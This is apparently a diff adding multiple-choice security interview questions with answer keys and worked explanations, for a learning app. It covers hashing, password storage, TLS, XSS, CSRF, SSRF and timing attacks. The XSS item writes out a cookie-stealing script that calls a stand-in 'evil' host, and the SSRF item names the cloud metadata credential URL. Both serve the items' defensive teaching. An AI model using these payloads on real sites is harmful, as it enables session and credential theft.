@@ -1,0 +1,194 @@
+# Interview prep: security. Asked on the Interview page, and (unless turned off in Settings) in the daily warm-up.
+- id: iv-sec-hash-vs-encrypt
+  topic: "Security"
+  question: "Hashing versus encryption:"
+  choices: ["They are the same", "Encryption is reversible with the key; a cryptographic hash is one-way: you cannot recover the input, only check whether another input gives the same hash", "Hashing needs a key, encryption does not", "Hashes are always longer than the input"]
+  answer: 1
+  explain: "Encrypt data you need to read back (messages, files). Hash data you only need to verify (file integrity, passwords with a slow password hash). Encoding (Base64) is neither: it hides nothing."
+  worked: |
+    1. Encrypt with key k → ciphertext → decrypt with k → original.
+    2. SHA-256("hello") → 32 bytes; no function turns them back into "hello".
+    3. To check a downloaded file, compare its hash with the published one.
+    4. Base64 is an encoding: anyone can reverse it, no key involved.
+
+- id: iv-sec-password-storage
+  topic: "Security"
+  question: "How should a server store user passwords?"
+  choices: ["As a slow, salted password hash (Argon2, bcrypt, scrypt), never the password itself", "Encrypted with AES so admins can recover them", "As SHA-256 of the password", "In plain text in a protected table"]
+  answer: 0
+  explain: "If the database leaks, plain or encrypted passwords are exposed. A fast hash like SHA-256 can be brute-forced at billions of guesses a second. A unique salt defeats precomputed tables; a deliberately slow, memory-hard function makes each guess expensive."
+  worked: |
+    1. On sign-up: generate a random salt, compute `argon2id(password, salt, cost)`, store salt + hash.
+    2. On login: recompute with the stored salt and compare (in constant time).
+    3. A leaked table reveals no passwords directly.
+    4. Each guess costs ~100 ms instead of nanoseconds, and every user needs a separate attack because the salts differ.
+
+- id: iv-sec-symmetric-asymmetric
+  topic: "Security"
+  question: "Why does TLS use both public-key (asymmetric) and symmetric cryptography?"
+  choices: ["For backwards compatibility only", "Symmetric encryption is not secure", "Asymmetric crypto is faster", "Public-key crypto solves agreeing on a key with a stranger and proving identity, but is slow; the agreed key then drives fast symmetric encryption (AES, ChaCha20) for the data"]
+  answer: 3
+  explain: "Asymmetric algorithms (RSA, ECDH, Ed25519) need no shared secret in advance, but are orders of magnitude slower. So they are used for the handshake: authenticate the server, agree on a session key. Bulk data uses the fast symmetric cipher."
+  worked: |
+    1. Symmetric: one shared key, very fast, but how do two strangers share it safely?
+    2. Asymmetric: a public key anyone can use, a private key only the owner has. Slow.
+    3. TLS: the server proves who it is with its certificate's key; both do an ephemeral Diffie-Hellman to agree on a secret.
+    4. That secret becomes the symmetric session key for everything after.
+
+- id: iv-sec-certificate
+  topic: "Security"
+  question: "What does a server's TLS certificate prove?"
+  choices: ["That the server has no bugs", "That the site is not a scam", "That a certificate authority the browser trusts has vouched that this public key belongs to this domain name", "That the connection is fast"]
+  answer: 2
+  explain: "The certificate binds a domain to a public key, signed by a CA. The browser checks the signature chain up to a trusted root, the name, and the dates. It proves you reached the domain's real owner, not that the owner is honest."
+  worked: |
+    1. The server sends its certificate: domain, public key, validity, the CA's signature.
+    2. The browser verifies the signature with the CA's key (and up the chain to a root it trusts).
+    3. It checks the domain matches the URL and the certificate is in date and not revoked.
+    4. Then the server must prove it holds the matching private key during the handshake.
+
+- id: iv-sec-xss
+  topic: "Security"
+  question: "What is cross-site scripting (XSS)?"
+  choices: ["Using two sites at once", "An attacker gets their script to run in other users' browsers on your site, usually by injecting it through content the site displays without escaping", "A way to share cookies between sites", "A denial-of-service attack"]
+  answer: 1
+  explain: "A comment containing `<script>` that the page inserts as HTML runs with the site's privileges: it can read the page, act as the user, steal tokens. Fix: escape output by context (frameworks like React do it by default), sanitize HTML you must allow, and add a Content Security Policy."
+  worked: |
+    1. A user posts a comment: `<script>fetch('//evil?c='+document.cookie)</script>`.
+    2. The site renders comments with raw HTML.
+    3. Every visitor's browser runs the script as part of the site.
+    4. Fix: render text as text (escaping `<` to `&lt;`), sanitize any rich HTML, mark session cookies HttpOnly, set a CSP.
+
+- id: iv-sec-csrf
+  topic: "Security"
+  question: "What does a CSRF attack exploit?"
+  choices: ["The browser automatically sending a user's cookies with requests to your site, even when a malicious page triggered the request", "A weak password", "An unpatched database", "A buffer overflow"]
+  answer: 0
+  explain: "If you are logged into your bank, a hidden form on evil.com can POST to bank.com/transfer and your cookie goes along. Defences: SameSite cookies, anti-CSRF tokens the attacker cannot read, and checking the Origin header."
+  worked: |
+    1. You are logged in to bank.com (session cookie).
+    2. You visit evil.com, which auto-submits a form to `bank.com/transfer?to=attacker`.
+    3. The browser attaches your bank.com cookie: the bank sees a valid session.
+    4. Defences: `SameSite=Lax/Strict` cookies, a secret per-form token, Origin checks.
+
+- id: iv-sec-buffer-overflow
+  topic: "Security"
+  question: "Why is a buffer overflow in C or C++ a security problem, not just a crash?"
+  choices: ["It only wastes memory", "It slows down the program", "It deletes files", "Writing past a buffer can overwrite nearby data, such as a return address or function pointer, letting an attacker redirect the program's control flow"]
+  answer: 3
+  explain: "`char buf[16]; strcpy(buf, input);` with 100 bytes of input overwrites the stack frame. Mitigations (stack canaries, non-executable stacks, ASLR) make exploitation harder; bounds-checked code (`std::string`, `std::span`, `.at()`) prevents it."
+  worked: |
+    1. A 16-byte stack buffer sits below the saved return address.
+    2. Copying 100 attacker-chosen bytes overwrites the return address.
+    3. When the function returns, it jumps where the attacker chose.
+    4. Prevent: never use unbounded copies; use `std::string`/`std::vector`; compile with sanitizers in testing and hardening flags in release.
+
+- id: iv-sec-least-privilege
+  topic: "Security"
+  question: "What is the principle of least privilege?"
+  choices: ["Users should have as few passwords as possible", "Admins should not log in", "Every program, user and service gets only the permissions it needs for its job, so a compromise or bug can do limited damage", "Only one user may access the system"]
+  answer: 2
+  explain: "A web server that runs as root turns any bug into full control of the machine. Running it as an unprivileged user, in a read-only container with no extra capabilities, limits the blast radius. The same goes for database accounts and API keys."
+  worked: |
+    1. The web app's database user only needs SELECT/INSERT/UPDATE on its tables, not DROP or other databases.
+    2. The process runs as a dedicated non-root user.
+    3. The container file system is read-only; only a temp directory is writable.
+    4. A bug in the app can then reach only what the app needed anyway.
+
+- id: iv-sec-authn-authz
+  topic: "Security"
+  question: "Authentication versus authorization:"
+  choices: ["They are the same", "Authentication establishes who you are (login); authorization decides what you are allowed to do", "Authorization comes first", "Authentication is only for admins"]
+  answer: 1
+  explain: "Logging in with a password and a second factor is authentication. Checking that user 42 may edit document 7 is authorization, and it must be checked on the server for every request, not just hidden in the UI."
+  worked: |
+    1. Authentication: password + one-time code → the server knows you are user 42.
+    2. Authorization: `PUT /documents/7`: is user 42 an editor of document 7?
+    3. A common bug (IDOR): checking only that the user is logged in, not that the object is theirs.
+    4. Check authorization server-side on every request.
+
+- id: iv-sec-input-validation
+  topic: "Security"
+  question: "Where must input validation happen to be a security control?"
+  choices: ["On the server (or whatever component enforces the rule), because clients can be modified or bypassed entirely", "In the browser's JavaScript only", "In the database only", "Nowhere: validation is only for user experience"]
+  answer: 0
+  explain: "Client-side checks are a convenience; anyone can send raw HTTP requests. Validate type, length and range on the server, preferably by allowing known-good shapes (allowlisting), and keep data and code separate (parameterized queries, escaping)."
+  worked: |
+    1. The form limits quantity to 1–10 in JavaScript.
+    2. An attacker sends `quantity=-1000` with curl.
+    3. Only the server's check stops it.
+    4. Prefer allowlists ("digits only, 1–10") over trying to block bad patterns.
+  lesson: domain.tooling.argument-parser
+
+- id: iv-sec-mfa
+  topic: "Security"
+  question: "Why does multi-factor authentication help even when a password leaks?"
+  choices: ["It makes passwords longer", "It encrypts the password", "It blocks all foreign IP addresses", "The attacker also needs a second factor of a different kind (something you have, such as a phone or security key, or something you are)"]
+  answer: 3
+  explain: "Factors: something you know (password), have (authenticator app, hardware key), are (biometrics). A leaked or phished password alone is not enough. Hardware keys (FIDO2/WebAuthn) also resist phishing, because they check the site's origin."
+  worked: |
+    1. Password reused on another site that was breached.
+    2. Attacker tries it on your account: correct password.
+    3. The login also needs a code from your phone or a tap on your key: the attacker does not have it.
+    4. SMS codes are weaker (SIM swapping); app codes or security keys are better.
+
+- id: iv-sec-random
+  topic: "Security"
+  question: "Why must session tokens come from a cryptographically secure random generator, not `std::rand` or `std::mt19937`?"
+  choices: ["They are faster", "`std::mt19937` cannot make large numbers", "Ordinary PRNGs are predictable: from a few outputs an attacker can compute the internal state and every future token", "It does not matter"]
+  answer: 2
+  explain: "Mersenne Twister is great for simulations and terrible for secrets: 624 outputs reveal its state. Use the OS's CSPRNG (`/dev/urandom`, `getrandom`, `BCryptGenRandom`, or a crypto library)."
+  worked: |
+    1. Tokens from `std::mt19937` seeded with the time.
+    2. The attacker gets a few tokens of their own, or guesses the seed from the server's start time.
+    3. They reconstruct the generator and predict other users' tokens.
+    4. Use the OS CSPRNG; note that `std::random_device` is not guaranteed to be cryptographic everywhere.
+  lesson: core.stdlib.time-random
+
+- id: iv-sec-defence-in-depth
+  topic: "Security"
+  question: "What does \"defence in depth\" mean?"
+  choices: ["Using one very strong firewall", "Layering several independent controls (input validation, least privilege, encryption, monitoring), so one failure does not compromise everything", "Hiding the source code", "Encrypting the database twice"]
+  answer: 1
+  explain: "Every control fails sometimes. With layers, an XSS bug is limited by a CSP, a stolen session by short expiry and MFA, a compromised service by least privilege, and an incident is noticed thanks to logging."
+  worked: |
+    1. Layer 1: validate and escape input.
+    2. Layer 2: CSP limits what injected script could do.
+    3. Layer 3: HttpOnly, SameSite cookies limit what it could steal.
+    4. Layer 4: logging and alerts notice unusual behaviour. Any one can fail without total compromise.
+
+- id: iv-sec-supply-chain
+  topic: "Security"
+  question: "Your app depends on 300 open-source packages. Which practice reduces supply-chain risk?"
+  choices: ["Pin exact versions with a lockfile, review and minimize dependencies, and scan for known vulnerabilities before updating", "Always install the newest version automatically", "Copy the code into your repository without reading it", "Use only packages with the most downloads"]
+  answer: 0
+  explain: "A compromised or malicious dependency runs with your app's privileges. Lockfiles make builds reproducible, so a hijacked new release does not slip in silently. Fewer dependencies means less to trust; vulnerability scanners flag known issues."
+  worked: |
+    1. Lockfile: the same exact versions and checksums every build.
+    2. Update deliberately, reading changelogs, and with vulnerability scanning (`npm audit`, Dependabot).
+    3. Prefer fewer, well-maintained dependencies.
+    4. Build in CI from the lockfile so nobody's machine pulls something different.
+
+- id: iv-sec-timing-attack
+  topic: "Security"
+  question: "Why should secret comparison (an HMAC or token check) be constant-time?"
+  choices: ["To save power", "To be thread-safe", "It does not matter for short secrets", "A comparison that stops at the first differing byte takes longer the more bytes match, so an attacker can measure the time and guess the secret byte by byte"]
+  answer: 3
+  explain: "`memcmp` or `==` exit early. Over many requests, timing differences of nanoseconds become measurable. A constant-time compare (OR together the XOR of every byte pair, then check once) takes the same time regardless."
+  worked: |
+    1. Server compares the given token with the real one using `==`.
+    2. A token whose first byte is right takes a tiny bit longer to reject.
+    3. The attacker tries all 256 first bytes, keeps the slowest, moves to the second byte.
+    4. Constant-time: `diff |= a[i] ^ b[i]` for every i, then `return diff == 0`.
+
+- id: iv-sec-owasp-ssrf
+  topic: "Security"
+  question: "A feature fetches any URL a user provides (\"import from URL\"). What is the risk?"
+  choices: ["None: it is just a download", "The URL may be too long", "Server-side request forgery: the user can make the server request internal addresses (cloud metadata, admin panels) that only the server can reach", "It uses too much bandwidth"]
+  answer: 2
+  explain: "The server sits inside the network. `http://169.254.169.254/` (cloud metadata with credentials) or `http://localhost:8080/admin` are reachable from it. Allowlist destinations, resolve and check the IP, block private ranges, and do not follow redirects blindly."
+  worked: |
+    1. User submits `http://169.254.169.254/latest/meta-data/iam/...`.
+    2. The server fetches it: from inside the cloud, it works, returning credentials.
+    3. The feature returns the content to the attacker.
+    4. Defences: allowlisted hosts, block private and link-local IPs after DNS resolution, restrict redirects, run the fetcher with no special network access.
